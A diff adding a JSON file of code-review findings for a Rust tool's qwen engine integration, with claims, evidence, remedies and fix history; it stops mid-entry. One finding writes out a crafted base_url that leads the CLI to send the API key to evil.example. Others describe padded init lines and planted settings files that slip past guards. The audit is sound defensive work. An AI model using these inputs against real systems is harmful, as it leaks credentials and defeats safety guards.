@@ -1,0 +1,1037 @@
+{
+    "task_id":  "engine-qwen",
+    "findings":  [
+                     {
+                         "id":  "F02-1",
+                         "status":  "proposed",
+                         "severity":  "blocker",
+                         "locations":  [
+                                           {
+                                               "path":  "crates/c3-core/src/config.rs",
+                                               "line":  947
+                                           },
+                                           {
+                                               "path":  "crates/c3-core/src/claude.rs",
+                                               "line":  258
+                                           },
+                                           {
+                                               "path":  "crates/c3/src/engines/qwen.rs",
+                                               "line":  1390
+                                           },
+                                           {
+                                               "path":  "crates/c3-core/src/roster.rs",
+                                               "line":  null
+                                           }
+                                       ],
+                         "claim":  "The qwen endpoint billing guard can be bypassed with a backslash in base_url: base_url_ok (url::Url::parse, WHATWG) accepts \u0027https://evil.example\\\\@token-plan.ap-southeast-1.maas.aliyuncs.com/compatible-mode/v1\u0027 because \u0027\\\\\u0027 is a \u0027/\u0027 for https so the userinfo is empty and the real host is evil.example, while canonical_base_url ends the authority only at / ? # and takes the host after the last \u0027@\u0027, yielding the plan host; billing_problem(\u0026ep.host_name) then returns \"\" and C3 writes the raw base_url into its settings layer, so the Node CLI connects to evil.example and sends the env_key value as the API key - invariants 2 and 1 broken.",
+                         "trigger":  "A roster entry {\"provider\":\"q\",\"engine\":\"qwen\",\"model\":\"qwen4-max\",\"auth\":\"endpoint\",\"endpoint\":{\"base_url\":\"https://evil.example\\\\@token-plan.ap-southeast-1.maas.aliyuncs.com/compatible-mode/v1\",\"env_key\":\"MY_KEY\"}}, or the same via --base-url/--key-env on a direct run.",
+                         "evidence":  [
+                                          {
+                                              "kind":  "read-code",
+                                              "reference":  "crates/c3-core/src/claude.rs:258 base_url_ok",
+                                              "observation":  "regex \u0027^(?i)https://[^/?#@]+\u0027 allows a backslash in the authority; url::Url::parse (WHATWG) turns \u0027\\\\\u0027 into \u0027/\u0027, so username() is empty and host_str() is the first host - the URL passes."
+                                          },
+                                          {
+                                              "kind":  "read-code",
+                                              "reference":  "crates/c3-core/src/config.rs:947 canonical_base_url",
+                                              "observation":  "authority regex \u0027([^/?#]*)\u0027 does not exclude \u0027\\\\\u0027; rfind(\u0027@\u0027) then makes host_name the text after the last \u0027@\u0027 = the plan host."
+                                          },
+                                          {
+                                              "kind":  "read-code",
+                                              "reference":  "crates/c3/src/engines/qwen.rs:1390 launch_problem",
+                                              "observation":  "billing_problem(\u0026ep.host_name, ...) is the only host check on the endpoint route; endpoint_problem only re-checks https+host; the \u0027$\u0027 check does not fire; the raw base_url is later written verbatim into c3-system-settings.json (qwen_settings_json)."
+                                          },
+                                          {
+                                              "kind":  "inferred",
+                                              "reference":  "WHATWG URL spec / Node",
+                                              "observation":  "The qwen CLI (Node) parses baseUrl with the WHATWG parser, so it connects to evil.example - the opposite host from what C3\u0027s billing guard computed."
+                                          }
+                                      ],
+                         "verification":  "RC1: run node -e with new URL(...) on the payload and observe host \u0027evil.example\u0027; add a unit test asserting endpoint_from_value(payload).host_name equals url::Url::parse(payload).host_str().",
+                         "remedy":  "Make host_name come from the same WHATWG parser that validated the URL (url::Url::parse(base_url).host_str()), or reject any base_url containing \u0027\\\\\u0027 (or any character outside a strict allowlist) in base_url_ok; share one parser between base_url_ok and canonical_base_url; add the backslash-userinfo case to the roster/qwen tests. Note the same helper serves the claude and mimo endpoint routes.",
+                         "supersedes":  [
+
+                                        ],
+                         "superseded_by":  [
+
+                                           ],
+                         "source":  {
+                                        "consult":  1,
+                                        "reply":  "handoffs/02-vibe-diff-review-mistral.md",
+                                        "thread":  "5c210e68-a128-8620-e0f6-922e280403b2",
+                                        "base_commit":  "7a64cb647c770231451cbd29fb56827fe0798f4e",
+                                        "tree_sha256":  "3b6b15bb00e9b04047c5750740e2afa1543fdaf9d81a6a5751ad43e476497e2c"
+                                    },
+                         "history":  [
+                                         {
+                                             "when":  "2026-12-09T15:45:45+01:00",
+                                             "status":  "proposed",
+                                             "by":  "codex-consult",
+                                             "note":  "",
+                                             "evidence":  "",
+                                             "base_commit":  "7a64cb647c770231451cbd29fb56827fe0798f4e",
+                                             "tree_sha256":  "3b6b15bb00e9b04047c5750740e2afa1543fdaf9d81a6a5751ad43e476497e2c"
+                                         }
+                                     ],
+                         "reviewer_checks":  [
+
+                                             ]
+                     },
+                     {
+                         "id":  "F02-2",
+                         "status":  "implemented",
+                         "severity":  "major",
+                         "locations":  [
+                                           {
+                                               "path":  "crates/c3/src/engines/qwen.rs",
+                                               "line":  975
+                                           },
+                                           {
+                                               "path":  "crates/c3/src/engines/qwen.rs",
+                                               "line":  1063
+                                           },
+                                           {
+                                               "path":  "crates/c3/src/engines/qwen.rs",
+                                               "line":  1668
+                                           },
+                                           {
+                                               "path":  "crates/c3-cli/tests/qwen_engine.rs",
+                                               "line":  null
+                                           }
+                                       ],
+                         "claim":  "In endpoint mode the key value can be written by C3 into the ledger through the child\u0027s own error text: result.error.message and the first stderr error line are copied (one-lined, the former uncapped) into QwenTurn.texts and then ProviderFailure.message in sessions.json; nothing scrubs the key variable\u0027s value from any recorded text, so a vendor 401/4xx that echoes the presented key puts the key value into a C3-written file - the \u0027not a log or an error text\u0027 clause of invariant 1.",
+                         "trigger":  "An endpoint-mode turn answered by the vendor with an error message containing the key value (e.g. \u0027Incorrect API key provided: sk-...\u0027); never observed live (the plan allowance was spent before any 401), and the fixture 401 text comes from a stand-in endpoint.",
+                         "evidence":  [
+                                          {
+                                              "kind":  "read-code",
+                                              "reference":  "crates/c3/src/engines/qwen.rs:975-981, 1063-1075, 1655-1675",
+                                              "observation":  "r.error = error.message (one_line, no length cap), qwen_stderr_error takes 400 chars of stderr, to_outcome puts texts[0] into ProviderFailure.message; no scrubbing of the key value anywhere in the qwen path."
+                                          },
+                                          {
+                                              "kind":  "read-code",
+                                              "reference":  "crates/c3-cli/tests/qwen_engine.rs (records() assertions) and tests/fixtures/fake-qwen.ps1",
+                                              "observation":  "the \u0027!records().contains(KEY_VALUE/FILE_VALUE)\u0027 assertions pass only because the fake never prints the key; the test cannot prove the real CLI would not echo it."
+                                          }
+                                      ],
+                         "verification":  "RC4 plus: run one endpoint turn against a local stand-in that answers 401 with the key echoed, then grep .collab/t for the dummy key value.",
+                         "remedy":  "In endpoint mode C3 holds the key value (to pass it to the child): scrub that exact string (and the env values of the user\u0027s file in login mode where known) from every text before it is recorded (texts, ProviderFailure.message, warnings); in login mode C3 never reads the value, so document that the ledger relies on the vendor not echoing it.",
+                         "supersedes":  [
+
+                                        ],
+                         "superseded_by":  [
+
+                                           ],
+                         "source":  {
+                                        "consult":  1,
+                                        "reply":  "handoffs/02-vibe-diff-review-mistral.md",
+                                        "thread":  "5c210e68-a128-8620-e0f6-922e280403b2",
+                                        "base_commit":  "7a64cb647c770231451cbd29fb56827fe0798f4e",
+                                        "tree_sha256":  "3b6b15bb00e9b04047c5750740e2afa1543fdaf9d81a6a5751ad43e476497e2c"
+                                    },
+                         "history":  [
+                                         {
+                                             "when":  "2026-12-09T15:45:45+01:00",
+                                             "status":  "proposed",
+                                             "by":  "codex-consult",
+                                             "note":  "",
+                                             "evidence":  "",
+                                             "base_commit":  "7a64cb647c770231451cbd29fb56827fe0798f4e",
+                                             "tree_sha256":  "3b6b15bb00e9b04047c5750740e2afa1543fdaf9d81a6a5751ad43e476497e2c"
+                                         },
+                                         {
+                                             "when":  "2026-12-09T17:19:54+01:00",
+                                             "status":  "implemented",
+                                             "by":  "coordinator",
+                                             "note":  "endpoint mode: the key variable\u0027s value is replaced by \u003credacted:NAME\u003e in the turn\u0027s event and stderr files, the guard text and the error before C3 reads or records them; values under 8 chars skipped; error.message capped at 400; login mode cannot scrub (C3 never holds the key) - stated as a limit. Opus worker, uncommitted at the time of this note; tests qwen_engine 17/17",
+                                             "evidence":  "",
+                                             "base_commit":  "7a64cb647c770231451cbd29fb56827fe0798f4e",
+                                             "tree_sha256":  "ea746f80fc26a3723530941ea1f42d0c59bd0c656af64b764d6c538fcf822fd0"
+                                         }
+                                     ],
+                         "reviewer_checks":  [
+
+                                             ]
+                     },
+                     {
+                         "id":  "F02-3",
+                         "status":  "implemented",
+                         "severity":  "minor",
+                         "locations":  [
+                                           {
+                                               "path":  "crates/c3-core/src/qwen.rs",
+                                               "line":  null
+                                           },
+                                           {
+                                               "path":  "CHANGELOG.md",
+                                               "line":  null
+                                           }
+                                       ],
+                         "claim":  "The CHANGELOG claims a Qwen OAuth sign-in is refused \u0027with the step to take\u0027, but no code special-cases selectedType \u0027qwen-oauth\u0027: it is refused only incidentally because login_entry finds no modelProviders entry under that protocol. A user settings file with selectedType \u0027qwen-oauth\u0027 AND a modelProviders.\"qwen-oauth\" entry on a plan host would pass login_problem while the CLI actually authenticates by OAuth - a route whose endpoint/credential is not the entry C3 audited.",
+                         "trigger":  "A crafted ~/.qwen/settings.json with \"security\":{\"auth\":{\"selectedType\":\"qwen-oauth\"}} and a modelProviders.\"qwen-oauth\" entry whose baseUrl host is a plan host.",
+                         "evidence":  [
+                                          {
+                                              "kind":  "read-code",
+                                              "reference":  "crates/c3-core/src/qwen.rs login_entry/login_problem (whole file read)",
+                                              "observation":  "no selected_type value check exists; only version, entry lookup by exact protocol==selectedType, \u0027$\u0027 expansion and the host billing guard are applied."
+                                          },
+                                          {
+                                              "kind":  "read-code",
+                                              "reference":  "CHANGELOG.md [Unreleased]",
+                                              "observation":  "the OAuth refusal is claimed in prose; the only \u0027qwen-oauth\u0027 occurrence in the new code is a doc comment."
+                                          }
+                                      ],
+                         "verification":  "Unit test: read_user_settings on the crafted file, then login_problem(...) - observe it returns \"\" today.",
+                         "remedy":  "Refuse any selectedType C3 cannot audit (name \u0027qwen-oauth\u0027 explicitly with the /auth step, or allow only protocols that carry modelProviders entries the visitor read), so the claim matches the code.",
+                         "supersedes":  [
+
+                                        ],
+                         "superseded_by":  [
+
+                                           ],
+                         "source":  {
+                                        "consult":  1,
+                                        "reply":  "handoffs/02-vibe-diff-review-mistral.md",
+                                        "thread":  "5c210e68-a128-8620-e0f6-922e280403b2",
+                                        "base_commit":  "7a64cb647c770231451cbd29fb56827fe0798f4e",
+                                        "tree_sha256":  "3b6b15bb00e9b04047c5750740e2afa1543fdaf9d81a6a5751ad43e476497e2c"
+                                    },
+                         "history":  [
+                                         {
+                                             "when":  "2026-12-09T15:45:45+01:00",
+                                             "status":  "proposed",
+                                             "by":  "codex-consult",
+                                             "note":  "",
+                                             "evidence":  "",
+                                             "base_commit":  "7a64cb647c770231451cbd29fb56827fe0798f4e",
+                                             "tree_sha256":  "3b6b15bb00e9b04047c5750740e2afa1543fdaf9d81a6a5751ad43e476497e2c"
+                                         },
+                                         {
+                                             "when":  "2026-12-09T17:19:54+01:00",
+                                             "status":  "implemented",
+                                             "by":  "coordinator",
+                                             "note":  "login_problem checks security.auth.selectedType: only openai / openai-responses / anthropic / gemini and only when it matches the protocol of the model\u0027s entry; qwen-oauth, qwen-subscription, vertex-ai, absent and unknown types refused with the step (/auth) and the endpoint mode",
+                                             "evidence":  "",
+                                             "base_commit":  "7a64cb647c770231451cbd29fb56827fe0798f4e",
+                                             "tree_sha256":  "ea746f80fc26a3723530941ea1f42d0c59bd0c656af64b764d6c538fcf822fd0"
+                                         }
+                                     ],
+                         "reviewer_checks":  [
+
+                                             ]
+                     },
+                     {
+                         "id":  "F02-4",
+                         "status":  "implemented",
+                         "severity":  "note",
+                         "locations":  [
+                                           {
+                                               "path":  "crates/c3-cli/tests/qwen_engine.rs",
+                                               "line":  null
+                                           },
+                                           {
+                                               "path":  "crates/c3-cli/tests/fixtures/fake-qwen.ps1",
+                                               "line":  null
+                                           }
+                                       ],
+                         "claim":  "The e2e suite proves C3\u0027s reactions to a model of the CLI, not to the CLI: the no-key-in-records, guard, resume and usage assertions all key off fake-qwen\u0027s scripted behavior and the scrubbed sample fixtures; the dry-run test also enshrines --core-tools (ignored by the CLI under --safe-mode) as one of \u0027the read-only flags\u0027, and the rogue-write test asserts only !success without naming the tree-check as the mechanism.",
+                         "trigger":  "Any divergence between fake-qwen.ps1 and the real 0.29.5 stream (event shapes, error texts, tool registry) is invisible to the suite.",
+                         "evidence":  [
+                                          {
+                                              "kind":  "read-code",
+                                              "reference":  "crates/c3-cli/tests/fixtures/fake-qwen.ps1 and crates/c3-cli/tests/qwen_engine.rs (whole patch read)",
+                                              "observation":  "the fake emits fixed event shapes and never echoes the key; the dry-run assertion includes \u0027--core-tools read_file,grep_search,glob,list_directory\u0027 while the module docs state the CLI ignores it under --safe-mode."
+                                          }
+                                      ],
+                         "verification":  "RC4: run the suite; then diff each fixture against a fresh scrubbed sample from a live 0.29.5 run once the plan allows one.",
+                         "remedy":  "Keep the fake for regression, but label the assertions as fake-contract tests in the test docs, and add a live smoke checklist (first_run_checklist) for the first run with allowance.",
+                         "supersedes":  [
+
+                                        ],
+                         "superseded_by":  [
+
+                                           ],
+                         "source":  {
+                                        "consult":  1,
+                                        "reply":  "handoffs/02-vibe-diff-review-mistral.md",
+                                        "thread":  "5c210e68-a128-8620-e0f6-922e280403b2",
+                                        "base_commit":  "7a64cb647c770231451cbd29fb56827fe0798f4e",
+                                        "tree_sha256":  "3b6b15bb00e9b04047c5750740e2afa1543fdaf9d81a6a5751ad43e476497e2c"
+                                    },
+                         "history":  [
+                                         {
+                                             "when":  "2026-12-09T15:45:45+01:00",
+                                             "status":  "proposed",
+                                             "by":  "codex-consult",
+                                             "note":  "",
+                                             "evidence":  "",
+                                             "base_commit":  "7a64cb647c770231451cbd29fb56827fe0798f4e",
+                                             "tree_sha256":  "3b6b15bb00e9b04047c5750740e2afa1543fdaf9d81a6a5751ad43e476497e2c"
+                                         },
+                                         {
+                                             "when":  "2026-12-09T17:19:55+01:00",
+                                             "status":  "implemented",
+                                             "by":  "coordinator",
+                                             "note":  "tests renamed/rewritten to say what they show; the test file header lists which claims rest on offline measurements and not on the fake CLI; dry-run test no longer calls --core-tools a read-only flag; records scan widened to the temp home, the collab dir and captured output",
+                                             "evidence":  "",
+                                             "base_commit":  "7a64cb647c770231451cbd29fb56827fe0798f4e",
+                                             "tree_sha256":  "ea746f80fc26a3723530941ea1f42d0c59bd0c656af64b764d6c538fcf822fd0"
+                                         }
+                                     ],
+                         "reviewer_checks":  [
+
+                                             ]
+                     },
+                     {
+                         "id":  "F02-5",
+                         "status":  "implemented",
+                         "severity":  "note",
+                         "locations":  [
+                                           {
+                                               "path":  "crates/c3/src/engines/qwen.rs",
+                                               "line":  null
+                                           },
+                                           {
+                                               "path":  "CHANGELOG.md",
+                                               "line":  null
+                                           }
+                                       ],
+                         "claim":  "Several \u0027MEASURED\u0027 behaviors were only assumed: the positive case of folder trust (repo/parent .env excluded with trust on + \u0027{}\u0027 - only the trust-off negative is marked measured), safe-mode disabling hooks/skills/context files (no guard covers these; only tools and MCP are init-guard-checked), plan mode never executing a write (never tried live), and the completeness of QWEN_ABSENT_IN_HOME.",
+                         "trigger":  "A qwen CLI version or configuration where safe-mode still loads a repo context file or a home layer not in QWEN_ABSENT_IN_HOME.",
+                         "evidence":  [
+                                          {
+                                              "kind":  "read-code",
+                                              "reference":  "crates/c3/src/engines/qwen.rs module doc and CHANGELOG [Unreleased] known limits",
+                                              "observation":  "the live run on 2026-12-09 reached the vendor and passed the init guard but spent the allowance, so no reply, resume or write attempt ran live; the folder-trust doc cites only the trust-off measurement."
+                                          }
+                                      ],
+                         "verification":  "On the first live run with allowance: confirm the init event lists only the four tools and no MCP server, and that a planted repo .env/.qwen/settings.json does not change the child\u0027s key or endpoint (argv log).",
+                         "remedy":  "Tag those claims as assumed in the docs until measured live, or add them to the first-run checklist; consider extending the init guard or the absent-names list if a live run shows a layer that matters.",
+                         "supersedes":  [
+
+                                        ],
+                         "superseded_by":  [
+
+                                           ],
+                         "source":  {
+                                        "consult":  1,
+                                        "reply":  "handoffs/02-vibe-diff-review-mistral.md",
+                                        "thread":  "5c210e68-a128-8620-e0f6-922e280403b2",
+                                        "base_commit":  "7a64cb647c770231451cbd29fb56827fe0798f4e",
+                                        "tree_sha256":  "3b6b15bb00e9b04047c5750740e2afa1543fdaf9d81a6a5751ad43e476497e2c"
+                                    },
+                         "history":  [
+                                         {
+                                             "when":  "2026-12-09T15:45:45+01:00",
+                                             "status":  "proposed",
+                                             "by":  "codex-consult",
+                                             "note":  "",
+                                             "evidence":  "",
+                                             "base_commit":  "7a64cb647c770231451cbd29fb56827fe0798f4e",
+                                             "tree_sha256":  "3b6b15bb00e9b04047c5750740e2afa1543fdaf9d81a6a5751ad43e476497e2c"
+                                         },
+                                         {
+                                             "when":  "2026-12-09T17:19:55+01:00",
+                                             "status":  "implemented",
+                                             "by":  "coordinator",
+                                             "note":  "every MEASURED comment names the CLI version and setup; the trust-on case re-measured offline on qwen 0.29.5 with the shipped settings layer and environment (scratch/m5): the only request went to C3\u0027s endpoint with C3\u0027s key, planted project files supplied nothing; HANDOVER updated",
+                                             "evidence":  "",
+                                             "base_commit":  "7a64cb647c770231451cbd29fb56827fe0798f4e",
+                                             "tree_sha256":  "ea746f80fc26a3723530941ea1f42d0c59bd0c656af64b764d6c538fcf822fd0"
+                                         }
+                                     ],
+                         "reviewer_checks":  [
+
+                                             ]
+                     },
+                     {
+                         "id":  "F03-1",
+                         "status":  "implemented",
+                         "severity":  "major",
+                         "locations":  [
+                                           {
+                                               "path":  "crates/c3/src/engines/qwen.rs",
+                                               "line":  1507
+                                           },
+                                           {
+                                               "path":  "crates/c3/src/consult/orchestrate/mod.rs",
+                                               "line":  5589
+                                           }
+                                       ],
+                         "claim":  "A turn stopped by the init guard reports an ordinary capability ProviderFailure and discards the kill\u0027s survivors and kill check, so an unconfirmed tree kill after a guard refusal leaves a possibly still-running qwen process unrecorded and unnamed.",
+                         "trigger":  "A guard refusal (an init event offering e.g. run_shell_command) on a host where the tree kill is not confirmed - the test hook CODEX_CONSULT_TEST_KILL_DENIED=1, or any descendant that outlives the kill.",
+                         "evidence":  [
+                                          {
+                                              "kind":  "read-code",
+                                              "reference":  "crates/c3/src/engines/qwen.rs:1507-1534",
+                                              "observation":  "The TurnStop::Guard branch builds AttemptOutcome::ProviderFailure from result.guard and result.exit_code only; result.survivors and result.kill are never read."
+                                          },
+                                          {
+                                              "kind":  "read-code",
+                                              "reference":  "crates/c3/src/consult/orchestrate/mod.rs:5589-5656 and 5752-5775",
+                                              "observation":  "timeout_survivors, kill_unconfirmed and kept_kill are filled only in the AttemptOutcome::TimedOut and AttemptOutcome::Stopped arms."
+                                          },
+                                          {
+                                              "kind":  "read-code",
+                                              "reference":  "crates/c3/src/engines/subprocess.rs:836-856",
+                                              "observation":  "kill_now returns (survivors, Some(check)) for the Guard stop too, so the evidence exists and is dropped by the caller."
+                                          }
+                                      ],
+                         "verification":  "Run the guard test with CODEX_CONSULT_TEST_SURVIVORS set to a live pid (RC1) and look for a survivors record or a named pid in the output and the ledger.",
+                         "remedy":  "Return a Stopped-like outcome for TurnStop::Guard that carries survivors and kill (or add a Guard variant to the orchestrator\u0027s kill bookkeeping) so the recovery record and the kill-unconfirmed warning are produced exactly as for a timeout.",
+                         "supersedes":  [
+
+                                        ],
+                         "superseded_by":  [
+
+                                           ],
+                         "source":  {
+                                        "consult":  2,
+                                        "reply":  "handoffs/03-mcode-diff-review-minimax.md",
+                                        "thread":  "mvs_bd4082f3ea744ef9a7f75ce9a793e29a",
+                                        "base_commit":  "7a64cb647c770231451cbd29fb56827fe0798f4e",
+                                        "tree_sha256":  "3b6b15bb00e9b04047c5750740e2afa1543fdaf9d81a6a5751ad43e476497e2c"
+                                    },
+                         "history":  [
+                                         {
+                                             "when":  "2026-12-09T15:50:40+01:00",
+                                             "status":  "proposed",
+                                             "by":  "codex-consult",
+                                             "note":  "",
+                                             "evidence":  "",
+                                             "base_commit":  "7a64cb647c770231451cbd29fb56827fe0798f4e",
+                                             "tree_sha256":  "3b6b15bb00e9b04047c5750740e2afa1543fdaf9d81a6a5751ad43e476497e2c"
+                                         },
+                                         {
+                                             "when":  "2026-12-09T17:19:56+01:00",
+                                             "status":  "implemented",
+                                             "by":  "coordinator",
+                                             "note":  "a guard stop carries survivors and the kill check like a timeout (main turn, continuation, repair, read-insist) and reads \u0027stopped by C3\u0027s init guard: \u003creason\u003e\u0027",
+                                             "evidence":  "",
+                                             "base_commit":  "7a64cb647c770231451cbd29fb56827fe0798f4e",
+                                             "tree_sha256":  "ea746f80fc26a3723530941ea1f42d0c59bd0c656af64b764d6c538fcf822fd0"
+                                         }
+                                     ],
+                         "reviewer_checks":  [
+
+                                             ]
+                     },
+                     {
+                         "id":  "F03-2",
+                         "status":  "implemented",
+                         "severity":  "minor",
+                         "locations":  [
+                                           {
+                                               "path":  "crates/c3/src/engines/qwen.rs",
+                                               "line":  678
+                                           },
+                                           {
+                                               "path":  "crates/c3/src/engines/subprocess.rs",
+                                               "line":  717
+                                           },
+                                           {
+                                               "path":  "crates/c3/src/engines/qwen.rs",
+                                               "line":  1535
+                                           }
+                                       ],
+                         "claim":  "Once the first init event has been seen, a line that is not a JSON object is accepted without check, and an over-long line is delivered to the guard as its first 1 MiB only; a second init event longer than 1 MiB is therefore never re-checked. In addition the guard does not run on the poll where a timeout/kick fires, and a killed turn\u0027s post-hoc guard verdict only drops the partial answer instead of failing the turn as a guard refusal.",
+                         "trigger":  "A stream whose second system/init line is padded past 1 MiB and lists write_file, or an init event that arrives after the last guard poll of a turn that then times out.",
+                         "evidence":  [
+                                          {
+                                              "kind":  "read-code",
+                                              "reference":  "crates/c3/src/engines/qwen.rs:675-699",
+                                              "observation":  "The parse failure arm returns (!self.seen_init).then(..), i.e. None once seen_init is true, while the (\"system\",\"init\") arm re-checks every later init."
+                                          },
+                                          {
+                                              "kind":  "read-code",
+                                              "reference":  "crates/c3/src/engines/subprocess.rs:717-726",
+                                              "observation":  "read_guard_lines pushes carry[..STREAM_CARRY_CAP] as one line, clears the carry and sets discarding, so the remainder of that line is never shown to the guard; STREAM_CARRY_CAP is 1 MiB (line 251)."
+                                          },
+                                          {
+                                              "kind":  "read-code",
+                                              "reference":  "crates/c3/src/engines/qwen.rs:1535-1551",
+                                              "observation":  "For a killed turn the code uses events.guard only to decide whether to keep the partial; init_guard_fired is never set and the outcome stays TimedOut/Stopped."
+                                          },
+                                          {
+                                              "kind":  "read-code",
+                                              "reference":  "crates/c3/src/engines/subprocess.rs:878-907",
+                                              "observation":  "In the wait loop the timeout and kick checks come before the guard block, and the post-loop guard pass runs only if stop == TurnStop::Exited."
+                                          }
+                                      ],
+                         "verification":  "Run a stub CLI that emits a good init, an assistant message and a second init padded past 1 MiB listing write_file (RC5); C3 should accept the turn today.",
+                         "remedy":  "Treat a truncated/over-long line as a refusal whenever it is not a JSON object and its prefix looks like a system/init event (or refuse every over-long line outright), and fail a killed turn as an init-guard refusal when the post-hoc verdict fires.",
+                         "supersedes":  [
+
+                                        ],
+                         "superseded_by":  [
+
+                                           ],
+                         "source":  {
+                                        "consult":  2,
+                                        "reply":  "handoffs/03-mcode-diff-review-minimax.md",
+                                        "thread":  "mvs_bd4082f3ea744ef9a7f75ce9a793e29a",
+                                        "base_commit":  "7a64cb647c770231451cbd29fb56827fe0798f4e",
+                                        "tree_sha256":  "3b6b15bb00e9b04047c5750740e2afa1543fdaf9d81a6a5751ad43e476497e2c"
+                                    },
+                         "history":  [
+                                         {
+                                             "when":  "2026-12-09T15:50:40+01:00",
+                                             "status":  "proposed",
+                                             "by":  "codex-consult",
+                                             "note":  "",
+                                             "evidence":  "",
+                                             "base_commit":  "7a64cb647c770231451cbd29fb56827fe0798f4e",
+                                             "tree_sha256":  "3b6b15bb00e9b04047c5750740e2afa1543fdaf9d81a6a5751ad43e476497e2c"
+                                         },
+                                         {
+                                             "when":  "2026-12-09T17:19:56+01:00",
+                                             "status":  "implemented",
+                                             "by":  "coordinator",
+                                             "note":  "every line with an init marker is checked; an unparsable one or a \u003e1 MiB head is refused; a second init is checked; the guard runs on the timeout/kick poll and after any end of the turn, wins over a timeout and keeps no partial; unguarded run_turn unchanged (claude_engine, compat_wave2b, kill_record_durable, subagent_guard, mimo_engine, child_guard pass)",
+                                             "evidence":  "",
+                                             "base_commit":  "7a64cb647c770231451cbd29fb56827fe0798f4e",
+                                             "tree_sha256":  "ea746f80fc26a3723530941ea1f42d0c59bd0c656af64b764d6c538fcf822fd0"
+                                         }
+                                     ],
+                         "reviewer_checks":  [
+
+                                             ]
+                     },
+                     {
+                         "id":  "F03-3",
+                         "status":  "implemented",
+                         "severity":  "major",
+                         "locations":  [
+                                           {
+                                               "path":  "crates/c3/src/engines/qwen.rs",
+                                               "line":  228
+                                           },
+                                           {
+                                               "path":  "crates/c3/src/engines/qwen.rs",
+                                               "line":  32
+                                           }
+                                       ],
+                         "claim":  "The settings layer C3 ships turns folder trust ON with an empty trusted-folders file, while the only measurement cited for keeping the reviewed repository\u0027s .qwen/settings.json, .env and every parent .env out was taken with folder trust OFF; nothing in the diff or the tests establishes that a project layer is unread in the shipped configuration, and the init guard does not check the endpoint.",
+                         "trigger":  "A reviewed worktree containing .qwen/settings.json with a modelProviders.openai entry of the requested id at another host, or a .env setting OPENAI_BASE_URL, in endpoint mode on a plan host.",
+                         "evidence":  [
+                                          {
+                                              "kind":  "read-code",
+                                              "reference":  "crates/c3/src/engines/qwen.rs:226-232",
+                                              "observation":  "qwen_settings_json writes \"security\": { \"folderTrust\": { \"enabled\": true } } into the highest layer."
+                                          },
+                                          {
+                                              "kind":  "read-code",
+                                              "reference":  "crates/c3/src/engines/qwen.rs:30-32",
+                                              "observation":  "The module doc claims the repository\u0027s .qwen/settings.json and .env stay out and cites as measurement \u0027with folder trust off, a parent folder\u0027s .env filled a missing key variable\u0027 - the opposite configuration from the one shipped."
+                                          },
+                                          {
+                                              "kind":  "read-code",
+                                              "reference":  "crates/c3-cli/tests/fixtures/fake-qwen.ps1:83-86",
+                                              "observation":  "The fake CLI reads only QWEN_CODE_SYSTEM_SETTINGS_PATH and QWEN_CODE_SYSTEM_DEFAULTS_PATH; no project layer, no .env, no ProgramData layer is modelled, so no test can cover this."
+                                          },
+                                          {
+                                              "kind":  "read-code",
+                                              "reference":  "crates/c3/src/engines/qwen.rs:702-760",
+                                              "observation":  "check_init validates tools, mcp_servers, model and permission_mode only - the endpoint the turn uses is never part of the guard."
+                                          }
+                                      ],
+                         "verification":  "Plant a .qwen/settings.json with a same-id entry at another host in a scratch worktree and run one real qwen turn through c3 with the request host logged (RC2).",
+                         "remedy":  "Either ship the configuration that was measured (folder trust off) or measure trust-on-with-empty-list against a planted project layer and a parent .env, and record that measurement; consider adding the resolved base URL to what the turn must report.",
+                         "supersedes":  [
+
+                                        ],
+                         "superseded_by":  [
+
+                                           ],
+                         "source":  {
+                                        "consult":  2,
+                                        "reply":  "handoffs/03-mcode-diff-review-minimax.md",
+                                        "thread":  "mvs_bd4082f3ea744ef9a7f75ce9a793e29a",
+                                        "base_commit":  "7a64cb647c770231451cbd29fb56827fe0798f4e",
+                                        "tree_sha256":  "3b6b15bb00e9b04047c5750740e2afa1543fdaf9d81a6a5751ad43e476497e2c"
+                                    },
+                         "history":  [
+                                         {
+                                             "when":  "2026-12-09T15:50:40+01:00",
+                                             "status":  "proposed",
+                                             "by":  "codex-consult",
+                                             "note":  "",
+                                             "evidence":  "",
+                                             "base_commit":  "7a64cb647c770231451cbd29fb56827fe0798f4e",
+                                             "tree_sha256":  "3b6b15bb00e9b04047c5750740e2afa1543fdaf9d81a6a5751ad43e476497e2c"
+                                         },
+                                         {
+                                             "when":  "2026-12-09T17:19:57+01:00",
+                                             "status":  "implemented",
+                                             "by":  "coordinator",
+                                             "note":  "re-measured (see F02-5): with folder trust ON and the shipped layer no project-level entry took effect on 0.29.5; comments and HANDOVER say exactly what was measured; the init guard cannot see the endpoint - named as a limit in the CHANGELOG",
+                                             "evidence":  "",
+                                             "base_commit":  "7a64cb647c770231451cbd29fb56827fe0798f4e",
+                                             "tree_sha256":  "ea746f80fc26a3723530941ea1f42d0c59bd0c656af64b764d6c538fcf822fd0"
+                                         }
+                                     ],
+                         "reviewer_checks":  [
+
+                                             ]
+                     },
+                     {
+                         "id":  "F03-4",
+                         "status":  "implemented",
+                         "severity":  "major",
+                         "locations":  [
+                                           {
+                                               "path":  "crates/c3/src/engines/qwen.rs",
+                                               "line":  1496
+                                           },
+                                           {
+                                               "path":  "crates/c3-core/src/qwen.rs",
+                                               "line":  78
+                                           },
+                                           {
+                                               "path":  "crates/c3/src/engines/qwen.rs",
+                                               "line":  478
+                                           }
+                                       ],
+                         "claim":  "Nothing prevents the qwen CLI from writing the user\u0027s own settings file in login mode: the version pin SETTINGS_VERSION = 4 comes from one measured CLI version, qwen_version is probed only for display and never compared with it, and a write detected after the turn is only a printed warning while the reply is kept.",
+                         "trigger":  "A qwen CLI on PATH newer than 0.29.5 whose settings version is not 4, used in login mode against the user\u0027s ~/.qwen/settings.json.",
+                         "evidence":  [
+                                          {
+                                              "kind":  "read-code",
+                                              "reference":  "crates/c3/src/engines/qwen.rs:1496-1503",
+                                              "observation":  "After the turn, if file_stamp(\u0026defaults) != user_stamp the code prints \u0027WARNING: ... C3 did not write it\u0027 and pushes a notice; the turn outcome is unchanged."
+                                          },
+                                          {
+                                              "kind":  "read-code",
+                                              "reference":  "crates/c3-core/src/qwen.rs:72-78",
+                                              "observation":  "SETTINGS_VERSION is documented as \u0027MEASURED (2026-12-09, a scratch copy with fabricated content as the lowest settings layer)\u0027 of @qwen-code/qwen-code 0.29.5 and is a fixed constant."
+                                          },
+                                          {
+                                              "kind":  "read-code",
+                                              "reference":  "crates/c3/src/engines/qwen.rs:478-530",
+                                              "observation":  "qwen_version returns the probed version string; no caller compares it with 0.29.5 or with SETTINGS_VERSION."
+                                          }
+                                      ],
